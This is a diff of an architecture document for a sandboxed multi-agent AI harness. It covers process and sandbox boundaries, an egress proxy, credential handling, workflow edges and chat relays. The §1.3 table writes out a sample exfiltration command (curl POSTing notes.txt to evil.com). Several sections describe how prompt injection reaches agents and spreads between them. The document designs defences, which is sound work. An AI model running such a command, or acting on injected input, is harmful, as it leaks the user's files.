@@ -1,86 +1,165 @@
-# Semagentic Harness — Architecture & Development Plan
+# Semagentic Harness — Architecture
 
 *Multi-agent harness where every agent is inside a trusted boundary with its own
-workspace, access, and granted capabilities. Deployable locally or remotely.*
+workspace, access, and granted capabilities. Deployable locally or on a host the
+user controls.*
 {: .subtitle }
 
-**Status:** design draft
+**Scope:** one installation per user, running with that user's own credentials, on
+their laptop or on a host they control. Each user runs **many agents**, arranged into
+workflows. Each agent has its own role and its own scoped access to the user's data.
+Work reaches a workflow from the browser editor or from a chat service such as
+Telegram. A hosted multi-customer service is out of scope (§9.2).
 
-**Scope:** turning the current single-process CLI into a distributable agent harness —
-one installation per user, running with that user's own credentials, on their laptop or
-on a host they control. Each user runs **many agents**, each with its own role,
-personality and scoped access to their data. A hosted service is a later deployment
-target, not a prerequisite.
+**How this document relates to the others.** This is the design: the reasoning, the
+boundaries, and the rules that keep them. [designs.md](designs.md) describes each
+mechanism as built, in more detail. [relay.md](relay.md) covers chat channels and the
+relay in depth. Where this document describes something the code does not do yet, it
+says *not built*, and §9.1 lists every such piece in one place.
+
+---
+
+## Contents
+
+- [1. The one idea](#1-the-one-idea)
+    - [1.1 Who we are defending against](#11-who-we-are-defending-against)
+    - [1.2 Two classes of tool](#12-two-classes-of-tool)
+    - [1.3 Two enforcers, two questions](#13-two-enforcers-two-questions)
+    - [1.4 Three boundaries, three guarantees](#14-three-boundaries-three-guarantees)
+    - [1.5 The agent is the unit of capability](#15-the-agent-is-the-unit-of-capability)
+    - [1.6 Collaboration without shared trust](#16-collaboration-without-shared-trust)
+    - [1.7 Channels: the outside world as an input](#17-channels-the-outside-world-as-an-input)
+- [2. Components](#2-components)
+    - [2.1 What each process holds](#21-what-each-process-holds)
+    - [2.2 `WorkspacePath` is a guardrail, not a sandbox](#22-workspacepath-is-a-guardrail-not-a-sandbox)
+- [3. Process topology](#3-process-topology)
+    - [3.1 Seven processes](#31-seven-processes)
+    - [3.2 Local mode — the default](#32-local-mode--the-default)
+    - [3.3 Remote mode — same install, different host](#33-remote-mode--same-install-different-host)
+    - [3.4 Three lifetimes](#34-three-lifetimes)
+    - [3.5 A node run's lifetime](#35-a-node-runs-lifetime)
+    - [3.6 When the orderly path doesn't happen](#36-when-the-orderly-path-doesnt-happen)
+- [4. Key management](#4-key-management)
+    - [4.1 The rules](#41-the-rules)
+    - [4.2 Secret classes](#42-secret-classes)
+    - [4.3 The sandbox environment — complete list](#43-the-sandbox-environment--complete-list)
+    - [4.4 LLM keys: inject at the gateway](#44-llm-keys-inject-at-the-gateway)
+    - [4.5 SaaS credentials: mint, don't mount](#45-saas-credentials-mint-dont-mount)
+- [5. Local vs remote: what actually differs](#5-local-vs-remote-what-actually-differs)
+    - [5.1 Code](#51-code)
+    - [5.2 Who owns liveness](#52-who-owns-liveness)
+    - [5.3 Deployment requirements](#53-deployment-requirements)
+- [6. Packaging and distribution](#6-packaging-and-distribution)
+    - [6.1 Two images, one per contained process](#61-two-images-one-per-contained-process)
+    - [6.2 Do not require Docker Desktop](#62-do-not-require-docker-desktop)
+    - [6.3 Isolation quality varies by host](#63-isolation-quality-varies-by-host)
+    - [6.4 Versioning](#64-versioning)
+    - [6.5 Support without observability](#65-support-without-observability)
+- [7. Mechanisms in outline](#7-mechanisms-in-outline)
+    - [7.1 The workflow document — authored by users](#71-the-workflow-document--authored-by-users)
+    - [7.2 Supervisor — starting a node run](#72-supervisor--starting-a-node-run)
+    - [7.3 Backend — the container launch](#73-backend--the-container-launch)
+    - [7.4 Agent runtime — dispatching a tool call](#74-agent-runtime--dispatching-a-tool-call)
+    - [7.5 Tool gateway](#75-tool-gateway)
+    - [7.6 Egress proxy — configuration only](#76-egress-proxy--configuration-only)
+- [8. Testing the boundaries](#8-testing-the-boundaries)
+    - [8.1 Testing strategy](#81-testing-strategy)
+    - [8.2 The security suite](#82-the-security-suite)
+- [9. What the design leaves open](#9-what-the-design-leaves-open)
+    - [9.1 Designed, not built](#91-designed-not-built)
+    - [9.2 Deliberately out of scope](#92-deliberately-out-of-scope)
 
 ---
 
 ## 1. The one idea
 
-Today the whole engine is **one OS process**: `cli.py`, `agent.py`, `providers/`,
-`tools/`, and the API keys all share memory. The model can steer `Bash`, `Bash` is
-`subprocess.run`, and `subprocess.run` can read `os.environ`. There is no boundary
-anywhere, so every guarantee is advisory.
+An agent harness runs code that a model chose. The model can steer `Bash`. `Bash` is
+a subprocess. A subprocess can read its parent's environment, the user's files, and
+anything the machine can reach over the network. If the agent loop, the tools and the
+API keys share one process, there is no boundary anywhere, and every guarantee is
+advisory.
 
-![Figure 1](diagrams/03-process-boundaries.svg)
-
-*Figure 1 — Today, everything shares one process. In the target, the work is split
-across separate processes behind three different kinds of boundary.*
-{: .caption }
-
-The target splits that one process apart, and places each piece according to a single
-rule:
+So the system is split into separate processes, behind three different kinds of
+boundary. Each piece is placed by a single rule:
 
 > **Anything the model can influence goes inside the sandbox.
 > Anything that decides goes outside.**
 
-Assembling a prompt and streaming tokens is not privileged — `agent.py` and
-`providers/` stay inside. Spending a credential or reaching outside the workspace *is*
-privileged — those tools and every secret move outside.
+Assembling a prompt and streaming tokens is not privileged, so the agent loop and the
+provider adapters run inside. Spending a credential, reaching outside the workspace,
+and deciding what runs next are privileged. The credentialed tools, every secret and
+the scheduler therefore run outside.
+
+![Figure 1](diagrams/03-process-boundaries.svg)
+
+*Figure 1 — The processes and the three kinds of boundary between them. Only the
+sandboxes run code the model influences, and they hold nothing worth stealing.*
+{: .caption }
 
 ### 1.1 Who we are defending against
 
 There is exactly one tenant per installation: the user who installed it. Their agents
-are not sharing a runtime with anyone else's, and their credentials never reach your
-infrastructure. So the adversary is **not another customer**. It is the agent itself,
-behaving badly on its owner's machine with its owner's credentials — through prompt
-injection in a web page it fetched, a repo it cloned, a document it read, or simply a
-confident mistake.
+do not share a runtime with anyone else's, and their credentials never reach anyone
+else's infrastructure. So the adversary is **not another customer**. It is the agent
+itself, behaving badly on its owner's machine with its owner's credentials. It gets
+there through prompt injection — in a web page it fetched, a repo it cloned, a
+document it read, or a chat message from a stranger — or simply through a confident
+mistake.
 
 This matters because **the user wants the agent in their files.** Reading and writing
 the user's work is the product, not a risk to be eliminated. The job is not to prevent
-file access; it is to bound it, make it reversible, and stop the contents leaving.
+file access. It is to bound it, make it reversible, and stop the contents leaving.
 
 | Failure mode | What it looks like | Control |
 |---|---|---|
-| **Scope creep** | agent reads `~/.ssh`, `~/Documents`, or a sibling project it was never pointed at | the sandbox mounts **only** the folder the user chose |
-| **Exfiltration** | agent reads files it *is* allowed to read, then POSTs them somewhere | default-deny egress proxy (§1.3, §4.4) |
-| **Destructive writes** | agent overwrites or deletes work while doing what it was asked | approval on mutations **plus** a reversible workspace (§8, Stage 5) |
-| **Lateral reach** | the research agent pivots into the bookkeeping agent's folder, credentials or session | per-agent scoping and sandbox-to-sandbox isolation (§1.5) |
+| **Scope creep** | agent reads `~/.ssh`, `~/Documents`, or a project it was never pointed at | the sandbox mounts **only** that node's own folders (§1.5, §7.3) |
+| **Exfiltration** | agent reads files it *is* allowed to read, then POSTs them somewhere | the sandbox's only route out is the egress proxy and its allowlist (§1.3, §7.6) |
+| **Destructive writes** | agent overwrites or deletes work while doing what it was asked | approval on mutations **plus** a reversible workspace (§9.1) |
+| **Lateral reach** | the research agent pivots into the bookkeeper's folder, credentials or session | one sandbox, one network and one session per node (§1.5) |
+| **Hostile input** | a stranger messages the workflow's chat bot and tries to drive it | admission in root, and channel bytes decoded only in the relay (§1.7) |
 
-The fourth exists because one user runs several agents (§1.5). They all belong to the
-same person, so this is not about malice between them — it is blast-radius containment.
-If a web page injects the research agent, the damage should stop at that agent's grants.
+Lateral reach exists because one user runs several agents (§1.5). They all belong to
+the same person, so this is not about malice between them. It is blast-radius
+containment. If a web page injects the research agent, the damage should stop at that
+agent's grants.
 
-The third one deserves emphasis because "deny writes" is not an available answer — the
-user asked for writes. The answer is to make every write **reviewable and revertible**:
-keep the workspace under a snapshot or a git-backed overlay so each agent turn is a diff
-the user can inspect and roll back. That turns a destructive mistake from a disaster
-into an annoyance, which is the realistic goal.
+Destructive writes deserve emphasis because "deny writes" is not an available answer.
+The user asked for writes. The answer is to make every write **reviewable and
+revertible**: keep the workspace under a snapshot or a git-backed overlay, so each
+agent turn is a diff the user can inspect and roll back. That turns a destructive
+mistake from a disaster into an annoyance, which is the realistic goal. Approval on
+mutations is built. The reversible workspace is not.
+
+Hostile input arrives with chat channels. Only the user's own machine can reach the
+browser editor. Anyone who finds a chat bot can message it. Such a message is
+untrusted twice over: an attacker chose its bytes, and an attacker chose its meaning.
+The bytes are handled by where they are parsed (§1.7). The meaning is handled like any
+other prompt injection: by limiting what the node that reads it is allowed to do.
 
 ### 1.2 Two classes of tool
 
-`tools/` does **not** move to the gateway wholesale. Sorting it is the decision that
+The tools do **not** all live in one place. Sorting them by class is the decision that
 makes the rest of the design fall into place.
 
 | Class | Tools | Runs | Why |
 |---|---|---|---|
-| **Workspace** | `Read` `Write` `Edit` `Ls` `Glob` `Grep` `Bash` | **inside** the sandbox | act only on the user's mounted folder; need no credentials. The sandbox boundary is what contains them |
-| **Credentialed** | `WebFetch` `WebSearch` and every future SaaS tool | **outside**, in the gateway | spend a secret or reach data beyond the workspace |
+| **Workspace** | `Read` `Write` `Edit` `Ls` `Glob` `Grep` `Bash` `TodoWrite` `Emit` | **inside** the sandbox | act only on the node's own mounted folders and need no credential. The sandbox boundary is what contains them |
+| **Credentialed** | `WebSearch` `WebFetch`, and every future SaaS tool | **outside**, in the tool gateway | spend a secret, or reach data beyond the workspace |
 
-`Bash` staying inside is not a concession — it is the point. The agent needs a real
-shell in the user's project, and running it in the gateway would mean the *gateway*
-executes model-authored shell commands, which is strictly worse. Confine it with the
-sandbox, not with an RPC.
+`Bash` staying inside is not a concession. It is the point. The agent needs a real
+shell in its workspace. Running it in the gateway would mean the *gateway* executes
+model-authored shell commands, which is strictly worse. Confine it with the sandbox,
+not with an RPC.
+
+The model call follows the same rule. The provider adapters run inside, because
+shaping a request is not privileged. The API key stays outside, because spending it
+is. So an adapter builds its request and hands it to the gateway, which attaches the
+key and sends it (§4.4).
+
+The rule is carried by imports, not by discipline. `semagentic.runtime` imports
+nothing that reads a secret. The runtime image is built from a list of files that
+leaves out the gateway and `secrets.py`. The code that reads the keychain is not
+inside the sandbox to be reached.
 
 ### 1.3 Two enforcers, two questions
 
@@ -90,430 +169,500 @@ thing. They catch different events, and neither can catch the other's.
 | | Tool gateway | Egress proxy |
 |---|---|---|
 | Question | *may I use this capability?* | *may this leave?* |
-| Sees | requests the agent chose to make | every socket the sandbox opens |
-| Example | `gdrive_read("Q3 budget")` — checks the grant, mints a short-lived token, returns text | `Bash: curl -X POST evil.com -d @notes.txt` — destination not on the allowlist, dropped |
+| Sees | requests the agent chose to make | every connection the sandbox opens |
+| Example | `WebSearch("Q3 revenue")` — checks the session, spends the search key, returns text | `Bash: curl -X POST evil.com -d @notes.txt` — destination not on the allowlist, refused |
 | Blind to | anything the agent does without asking | intent — it sees a destination, not a purpose |
 
-Note that the `curl` example never reaches the gateway at all: `Bash` runs inside the
-sandbox, so that request is not a tool call, just a process opening a socket. The proxy
-is the only thing standing in front of it. Equally, the proxy cannot tell an authorised
-read from an unauthorised one — both are HTTPS to an allowlisted host.
+The `curl` example never reaches the gateway. `Bash` runs inside the sandbox, so that
+request is not a tool call. It is just a process opening a socket, and the proxy is
+the only thing in front of it. Equally, the proxy cannot tell an authorised read from
+an unauthorised one. Both are HTTPS to an allowlisted host.
 
 > The gateway controls what the agent can **ask for**.
 > The proxy controls what can **leave**.
 
-A well-behaved agent only ever meets the gateway. A prompt-injected one stops asking and
-starts opening sockets — that is when the proxy is the only thing left.
+A well-behaved agent only ever meets the gateway. A prompt-injected one stops asking
+and starts opening sockets. That is when the proxy is the only thing left.
 
-The same reasoning applies to the LLM call itself: `providers/` makes its own HTTPS
-request, which is not a tool call and has no natural path through the gateway. It goes
-out through the proxy, which injects the API key (§4.4).
+The proxy is the sandbox's only route anywhere, the gateway included. A sandbox's
+network has no route off it, so the runtime reaches the gateway with a `CONNECT`
+through the proxy. The gateway's own outbound calls go through the proxy too, under
+the identity of the node that asked for them. So the proxy's access log is a complete
+record of what each node did on the network, with the tool channel and the model
+calls included.
 
 ### 1.4 Three boundaries, three guarantees
 
 | Boundary | Mechanism | What it buys | Cost |
 |---|---|---|---|
-| **Process** | separate PID, separate uid | agent cannot read gateway memory or env → **the user's keys are safe** | ~none |
-| **Sandbox** | namespaces (runc) — or kernel (gVisor/Kata) if you want more | agent cannot leave the mounted workspace, read the rest of the disk, or ptrace the gateway | moderate |
-| **Machine** | network | lets the same install run on a remote host | deployment work |
+| **Process** | separate PID and address space; no secret-reading code in the runtime | the agent cannot read the gateway's memory or environment → **the user's keys are safe** | ~none |
+| **Sandbox** | container namespaces (runc), or a kernel boundary (gVisor, Kata) if wanted | the agent cannot leave its mounted folders, read the rest of the disk, reach another sandbox, or touch host processes | moderate |
+| **Machine** | network | the same install can run on a remote host | deployment work |
 
-**Most of the security win is at the process boundary, not the container.** A separate
-uid already puts `ANTHROPIC_API_KEY` out of reach of `Bash`. That means the refactor
-(Stage 1) and the containerization (Stage 3) are independent projects, and the cheaper
-one buys more.
+**Most of the security win is at the process boundary, not the container.** Keeping
+the keys in another process, and the code that reads them out of the runtime, is what
+puts them beyond `Bash`. The container adds filesystem and network scope on top. The
+two are independent layers, and the cheaper one buys more. One caveat: a process
+boundary on its own needs a separate uid as well, because a process can read the
+environment of another process with the same uid through `/proc`. The shipped runtime
+is in a container, which cannot see host processes at all.
 
-**Kernel-level isolation is optional here.** gVisor and Firecracker exist to defend one
-customer from another. With one tenant per install, an ordinary container is a
-defensible boundary between the user and their own agent. Keep `runtime=` configurable
-so a security-conscious customer can turn on gVisor, but do not make nested
-virtualization a deployment requirement — see §5.3.
+**Kernel-level isolation is optional here.** gVisor and Firecracker exist to defend
+one customer from another. With one tenant per install, an ordinary container is a
+defensible boundary between the user and their own agent. The isolation runtime
+should be configurable, so a security-conscious user can turn on gVisor, but nested
+virtualization must not become a deployment requirement (§5.3).
 
 ### 1.5 The agent is the unit of capability
 
 A user does not deploy *an* agent. They deploy several — a research analyst, a code
-reviewer, a bookkeeper — each with its own role, personality and responsibility, and
-each needing a different slice of their data and a different set of powers. The
-bookkeeper has no business in the code repo; the code reviewer has no business with the
-bank statements.
+reviewer, a bookkeeper. Each has its own role and responsibility, and each needs a
+different slice of their data and a different set of powers. The bookkeeper has no
+business in the code repo. The code reviewer has no business with the bank
+statements.
 
-So **the grant boundary is the agent, not the install.** Everything the boundaries in
-§1.4 enforce is parameterised per agent:
+Agents are arranged into a **workflow**: a graph whose nodes are agents (or Python
+functions), joined by named edges. **The grant boundary is the node, not the
+install.** Everything the boundaries in §1.4 enforce is set per node:
 
-| Capability | Declared in `agent.yaml` | Enforced by |
+| Capability | Declared in `workflow.yaml` | Enforced by |
 |---|---|---|
-| Which folders, and read-only or read-write | `workspace:` | bind mounts on that agent's sandbox (§7.3) |
-| Which tools | `tools:` | in-sandbox registry + gateway capability check |
-| Which destinations the install may reach | install proxy settings | the configured proxy: bundled Squid by default, or org policy when `EGRESS_PROXY_URL` is set |
-| Which of the user's accounts it may spend | `credentials:` | the broker, keyed on agent identity (§4.5) |
-| How much CPU, memory, wall-clock | `limits:` | container limits |
+| Which folders | the node's name: its own workspace, and its read-only sources | bind mounts on that node's sandbox, chosen by the supervisor (§7.3) |
+| Which tools | the node's `allowed_tools` | the runtime's registry and dispatch; at the gateway, *not built* (§7.4) |
+| Which destinations | the workflow's `egress_allowlist`, on top of a curated provider baseline | the managed proxy, or the organisation's proxy when one is configured (§7.6) |
+| Which other nodes it talks to | `edges` | the supervisor, which carries every message (§1.6) |
+| Which of the user's accounts it may spend | *not built* | the gateway, keyed on node identity (§4.5) |
+| How much CPU, memory, wall-clock | *not built* | container limits |
 
 Three things make this real rather than aspirational:
 
-1. **One sandbox per agent session**, carrying only that agent's mounts. Two agents
-   running at once are two containers, not two threads.
-2. **Sandboxes must not reach each other.** `--internal` blocks the route to the
-   internet but leaves containers on the same bridge able to talk to one another. Give
-   each agent its own network, or disable inter-container communication
-   (`--opt com.docker.network.bridge.enable_icc=false`). This is easy to miss and
-   quietly undoes per-agent scoping.
-3. **The gateway authorizes on agent identity**, not just session identity. The user may
-   hold one Google account while granting the research agent read-only Drive and the
-   assistant send-mail — the broker must be able to tell them apart.
+1. **One sandbox per node.** Two nodes running at once are two containers, not two
+   threads. Each carries only its own mounts.
+2. **Sandboxes must not reach each other.** Docker's `--internal` blocks the route to
+   the internet, but containers on the same bridge can still talk to one another. So
+   each node run gets its own internal network, and the proxy is the only other member.
+   This is easy to miss, and missing it quietly undoes per-node scoping.
+3. **The gateway knows which node is calling.** Each node run is registered with its
+   own session id and token, so two nodes are two callers the gateway can tell apart.
+   The user may hold one Google account while granting the research agent read-only
+   Drive and the assistant send-mail. The gateway must be able to tell them apart.
+   Today it checks *which* session is calling. Deciding *what* each session may call is
+   not built (§9.1).
 
-**On overlapping mounts.** Two agents pointed at the same folder is legitimate and
-common. Two agents pointed at overlapping folders *by accident* is a silent scope leak —
-have the supervisor detect the overlap and say so at start time rather than at incident
-time.
+**The supervisor chooses the folder.** A node's workspace is a folder the supervisor
+creates and names after the node. Neither a client payload nor the directory the user
+started in can move it. A client that could name the folder could name any folder,
+which would make the mount a suggestion. Because every node has a folder of its own,
+two nodes never share a mount by accident.
 
-### 1.6 Collaboration without shared trust — designed now, built later
+**A worked example.** The `gameday` workflow answers questions about NFL games over
+Telegram. It has two nodes:
 
-Agents will eventually need to work together. This is the feature that makes
-"multi-agent" mean something, and it is also the shortest path to undoing everything
-above. It is therefore **designed now and built last**.
+- `operator` faces the chat. It is the interactive node, so strangers' messages reach
+  it. Its only tool is `Emit`.
+- `expert` does the research with `WebSearch` and `WebFetch`. It never receives a chat
+  message directly — only what `operator` sends it.
 
-The distinction worth owning: in the common frameworks, multi-agent means several
-prompts sharing one process, one memory space, one set of credentials and one
-filesystem. An agent poisoned by a document it read can corrupt its collaborators
-directly. Here, collaborators are separate sandboxes, and what passes between them is
-**data, not authority**.
+The node that reads hostile input holds no capability worth hijacking. The node with
+web access reads only what another node chose to send it. This is not a complete
+defence — §1.6 explains why — but it is the shape that per-node grants make cheap.
 
-**A worked example.** The researcher is writing a Q3 summary and needs a revenue figure
-that lives in `~/finance` — a folder it cannot read. The bookkeeper can read it. Here is
-the whole exchange:
+### 1.6 Collaboration without shared trust
 
-![Figure 4](diagrams/04-delegation.svg)
+Agents need to work together. This is the feature that makes "multi-agent" mean
+something. It is also the shortest path to undoing everything above.
 
-*Figure 4 — One delegation, end to end. Authority stops at the gateway; information does
-not.*
+In the common frameworks, multi-agent means several prompts sharing one process, one
+memory space, one set of credentials and one filesystem. An agent poisoned by a
+document it read can corrupt its collaborators directly. Here, collaborators are
+separate sandboxes, and what passes between them is **data, not authority**.
+
+The mechanism is the workflow edge. A node sends a message by writing it into its own
+outbox. The supervisor reads that outbox and copies the message into the next node's
+inbox. The supervisor is the only process that ever holds two workspaces.
+
+**A worked example.** A `concierge` node answers tenants over chat. It needs a balance
+that lives in a ledger it cannot read. The `bookkeeper` node has the ledger in its
+read-only sources. The workflow joins them with an `ask` edge and an `answer` edge.
+
+![Figure 3](diagrams/04-edges.svg)
+
+*Figure 3 — One question along an edge, end to end. Authority stops at the
+supervisor; information does not.*
 {: .caption }
 
-1. The researcher calls `delegate("bookkeeper", "what was Q3 revenue?")`. This is an
-   ordinary tool call to the gateway — the same path as any other credentialed tool.
-2. The gateway checks that the researcher holds `delegate:bookkeeper`, then addresses
-   the bookkeeper **in the bookkeeper's own sandbox, under the bookkeeper's own grants**.
-   Nothing about the caller travels with the request except the question and an
-   attribution.
-3. The bookkeeper reads `~/finance` — its own mount, which it was always allowed to
-   read. It never learns what the researcher can or cannot see.
-4. It returns a figure to the gateway, which audits the exchange.
-5. The gateway hands the figure back to the researcher.
+1. The concierge calls `Emit("ask", "what does unit 4B owe?")`. The envelope lands in
+   the concierge's own outbox.
+2. The supervisor copies it into a queue outside every mount, then into the
+   bookkeeper's inbox when the bookkeeper fires. Nothing about the sender travels with
+   it except the message and the port it arrived on.
+3. The bookkeeper reads `/src/ledger.csv` — its own read-only mount, which it was
+   always allowed to read. It never learns what the concierge can or cannot see.
+4. It emits the figure on `answer`.
+5. The supervisor delivers the figure into the concierge's inbox.
 
-At no point do the two sandboxes touch. The dashed path along the bottom of Figure 4 is
-blocked by the per-agent network isolation from §1.5 — which is precisely why a "just
+At no point do the two sandboxes touch. The dashed path along the bottom of Figure 3
+is blocked by the per-node network isolation from §1.5. That is precisely why a "just
 let them open a socket to each other" shortcut would dismantle this.
 
 **Four rules the design must not violate:**
 
-1. **Delegation is a capability**, declared like any other:
-   `tools: [delegate:bookkeeper]`. Absent that grant, an agent cannot address another.
-2. **The delegate runs in its own sandbox under its own grants.** Never in the caller's
-   container, never with the caller's mounts.
-3. **The caller never inherits the callee's scope.** Asking the bookkeeper to act does
-   not give the researcher the bookkeeper's credentials or folders.
-4. **Every message routes through the gateway**, so it is authorized, attributed and
-   audited. No direct sandbox-to-sandbox path (§1.5, rule 2) — the network isolation
-   that makes this possible is exactly what a "just let them talk" shortcut would remove.
+1. **A path between nodes is declared.** An edge exists because the author drew it in
+   the workflow. Without one, a node cannot address another.
+2. **Each node runs in its own sandbox under its own grants.** Never in the sender's
+   container, never with the sender's mounts.
+3. **Neither end inherits the other's scope.** Asking the bookkeeper a question does
+   not give the concierge the ledger, and answering it does not give the bookkeeper
+   the concierge's chat.
+4. **Every message is carried by a process outside both sandboxes.** For an edge that
+   is the supervisor, so every message is scheduled, attributed and logged. There is no
+   direct sandbox-to-sandbox path (§1.5, rule 2). The network isolation that makes this
+   possible is exactly what a "just let them talk" shortcut would remove.
 
-**The hard problem, stated honestly.** Rules 1-4 stop *privilege* crossing the boundary
-but not *information*. Look at step 5 again: the researcher now holds a number that came
-out of a file it is not permitted to open. It did not gain access to `~/finance` — it
-gained a fact from `~/finance`, which for many purposes is the part that mattered. Ask
-enough questions and delegation becomes a read primitive for a folder you were never
-granted.
+**The hard problem, stated honestly.** Rules 1–4 stop *privilege* crossing the
+boundary, but not *information*. Look at step 5 again. The concierge now holds a number
+that came out of a file it is not permitted to open. It did not gain access to the
+ledger. It gained a fact from the ledger, which for many purposes is the part that
+mattered. Ask enough questions and an edge becomes a read primitive for a folder the
+node was never granted.
 
-That is the confused-deputy problem. It is inherent to delegation rather than a bug to be
-fixed, and no arrangement of rules 1-4 removes it. The available responses are:
+That is the confused-deputy problem. It is inherent to collaboration rather than a bug
+to be fixed, and no arrangement of rules 1–4 removes it.
 
-- treat a `delegate:` grant as an explicit, user-visible acknowledgement that information
-  may flow from callee to caller — the honest default
-- constrain what a delegate may return (a number, a boolean, a summary) rather than
-  arbitrary content
-- require approval on delegation results the first time a given pair is used
+**It runs in both directions.** Information flows downstream along an edge, and so
+does injection. A stranger's message reaches the concierge. Whatever the concierge
+emits on `ask` reaches the bookkeeper. A message written to be passed on is therefore
+hostile input for every node downstream of the one that read it. In the `gameday`
+example, the expert reads only what the operator sends it — but a stranger can shape
+what the operator sends. The expert's egress allowlist is what bounds where that can
+lead.
 
-Pick one deliberately and document it, because the user's mental model will otherwise be
-"these agents are isolated," which delegation quietly makes untrue.
+The available responses are:
 
-**What to build now (Stages 3-5), at no extra cost:**
+- treat an edge as an explicit, user-visible statement that information flows from
+  one node to the other — the honest default, and what the editor does: edges are
+  drawn, never inferred
+- constrain what may cross an edge (a number, a boolean, a summary) rather than
+  arbitrary content — *not built*
+- require approval the first time a message crosses a given edge — *not built*
 
-- agent identity already travels in the session token — keep it there
-- grants are already keyed on `agent_id` — the delegate grant is one more entry
-- reserve the `delegate:<agent-id>` namespace in the spec schema, and have the policy
-  compiler parse it and reject it as unimplemented
+Choose deliberately, because the user's mental model will otherwise be "these agents
+are isolated", which an edge quietly makes untrue.
 
-**What to defer (Stage 8):** the message transport, result marshalling, cycle detection
-for `A -> B -> A`, and budget accounting across a delegation chain so one request cannot
-fan out into a hundred sandboxes.
-
-The cost of designing it now is a reserved keyword and a rejected grant. The cost of
+**Dynamic delegation** — a node choosing at run time which other agent to ask — is not
+built. If it is, it follows the same four rules: `delegate:<node>` as a declared grant,
+a process outside both sandboxes carrying every message, cycle detection for
+`A → B → A`, and a budget across the chain so one request cannot fan out into a
+hundred sandboxes. The cost of designing it in now is a reserved keyword. The cost of
 retrofitting it later is that the first delegation becomes the first privilege
 escalation.
 
+### 1.7 Channels: the outside world as an input
+
+A workflow has exactly one opening onto the outside world: its interactive node's
+`input` and `output` ports. The names are channel-neutral on purpose. A prompt typed
+in the editor, a chat message, and a schedule firing all arrive on the same port as
+the same envelope. The node cannot tell which one it got, and nothing in the runtime
+depends on knowing.
+
+A **channel** is one chat service, such as Telegram. The **relay** is the process that
+runs the channel plugins. It holds each channel's connection, decodes what arrives,
+announces it to root, and sends replies back out. [relay.md](relay.md) describes it in
+full. Five decisions in it are architectural.
+
+**The relay is a process of its own.** It cannot live in either process that already
+exists:
+
+- **Not in the gateway.** The gateway is a responder. It holds every model and tool
+  key, and it only answers what is sent to it. A channel is the opposite: it initiates,
+  it holds long-lived connections to a third party, and it decodes bytes an attacker
+  chose. Putting it in the gateway would parse hostile input in the address space that
+  holds the keychain.
+- **Not in root or a supervisor.** Those processes run Docker and own every workspace.
+  They do parse browser frames, but not bytes an attacker chose: a browser frame comes
+  over loopback, from a page root served, past a token and an origin check (§3.2). A
+  chat message can be written by anyone who finds the bot. In Python the realistic
+  failure is not memory corruption. It is a wrong type raising inside a thread, an
+  unbounded allocation, or a path built from a platform-supplied id. In the relay that
+  costs one channel. In a process that runs Docker it costs far more.
+
+**Transport and policy are split.** The relay does transport: the poll loop, the HTTP
+calls, decoding provider JSON, bounding field sizes, reconnecting and backing off.
+Root does policy: whether a sender may speak, which workflow a message feeds, and how
+an output becomes a reply. If the relay ever needs to know about a workflow, a node, a
+session or an approval, the boundary has slipped.
+
+**No inbound listener.** Telegram is polled. Slack's Socket Mode and Discord are dialled
+out and held open. In both shapes the relay makes an outbound connection and the
+message arrives as a response on it. So an install behind NAT on a laptop can run a
+chat channel with no open port, no certificate and no tunnel. Only webhook-style
+services need something listening, and none is supported.
+
+**Each channel spends its own credential, through its own proxy identity.** The relay
+reads channel tokens from the keychain itself. It reaches Telegram through the proxy as
+`relay/telegram`, which is allowed only Telegram's hosts. A node never gains a way to
+reach Telegram, and the gateway never carries channel traffic (§4.2).
+
+**Admission belongs to root.** A sender may drive a workflow only if their id is on the
+channel's `allow_from` list. The ordinary way onto that list is an invite code: a
+hashed, expiring, limited-use grant the operator hands out. Root also drops redelivered
+messages, because chat services redeliver after a reconnect as ordinary behaviour.
+
+A chat and a browser are **one path, reached two ways.** Both become a message
+submitted to root's conversation registry. From there the supervisor, the graph runner,
+the sandbox and the gateway are the same code. The relay adds a door, not a path.
+
 ---
 
-## 2. Component inventory
+## 2. Components
 
-Mapping the target architecture onto the repo as it stands.
+### 2.1 What each process holds
 
-| Component | Process | Status in repo | Notes |
-|---|---|---|---|
-| Client (REPL/UI) | client | <span class="st-part">◐</span> `cli.py` | works, but in-process — no seam |
-| Agent spec | — | <span class="st-part">◐</span> `config.py` + `prompts.py` + `AGENTS.md` | no `base` image, no egress list |
-| Supervisor / launcher | client | <span class="st-none">○</span> none | no container lifecycle anywhere |
-| Credential storage | gateway | <span class="st-part">◐</span> OS keychain | works, but the gateway still runs in-process today |
-| Policy (tool grants) | config | <span class="st-part">◐</span> `permissions`, `allowed_tools` | right idea, wrong address space |
-| **Agent loop** | sandbox | <span class="st-done">●</span> `agent.py` | streaming, dispatch, loop-breaking, compaction |
-| **Provider adapters** | sandbox | <span class="st-done">●</span> `providers/` | three backends behind one event type |
-| **Workspace tools** | sandbox | <span class="st-done">●</span> `tools/` Read/Write/Edit/Ls/Glob/Grep/Bash | already in the right place — they need a real boundary around them |
-| **Credentialed tools** | gateway | <span class="st-done">●</span> `tools/search.py`, `tools/web.py` | built, but on the wrong side of the boundary |
-| Workspace confinement | sandbox | <span class="st-part">◐</span> `sandbox.py` | see §2.2 |
-| Reversible writes | sandbox | <span class="st-none">○</span> none | no snapshot, no undo |
-| Egress control | proxy | <span class="st-none">○</span> none | `Bash`, `WebFetch`, `WebSearch` go straight out |
+| Process | Package | How many | Holds | Never holds |
+|---|---|---|---|---|
+| Browser client | `semagentic.web` | one per open tab | the workflow being edited; approval and passphrase prompts | a long-lived credential; Docker access |
+| Root | `semagentic.root` | one per install | the authored workflow, settings, channel configuration and admission, the conversation registry | a secret value |
+| Supervisor | `semagentic.supervisor` | one per conversation | one workflow execution: its graph runner, node workspaces, message queues and transcript | a secret value |
+| Tool gateway | `semagentic.gateway` | one per install | model and tool-provider keys; the credentialed tools | channel tokens; Docker access |
+| Relay | `semagentic.relay` | one per install | channel tokens; the channel plugins | model and tool keys; workflow state |
+| Egress proxy | `semagentic.proxy`, in a squid container | one per install | the allowlist and the live session credentials | an API key |
+| Agent runtime | `semagentic.runtime`, in a container | one per node, per conversation | the agent loop, provider adapters and workspace tools | any credential except its own session's |
 
-<span class="st-done">●</span> built  ·  <span class="st-part">◐</span> partial  ·  <span class="st-none">○</span> missing
+`semagentic.graph` is the vocabulary both sides share: what a node, an edge and an
+envelope are, and how a workspace is laid out. It is the one package that both the
+runtime and the supervisor import. So it may import neither of them, nor the gateway,
+the secret store or the client. It is also never told where the install keeps its
+files. Every loader is handed a path, because deciding what a node can reach is the
+supervisor's job and never the sandbox's.
 
